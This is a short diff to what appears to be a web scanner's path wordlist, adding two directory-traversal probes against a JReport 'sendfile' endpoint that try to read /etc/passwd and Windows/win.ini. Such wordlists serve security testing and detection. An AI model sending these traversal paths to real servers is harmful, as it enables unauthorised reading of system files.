@@ -76,3 +76,6 @@
 /owa/
 /feed/
 /api/v1/version
+
+/jreport/sendfile/help/../../../../../../../../../../../../../../etc/passwd
+/jreport/sendfile/help/../../../../../../../../../../../../../../Windows/win.ini
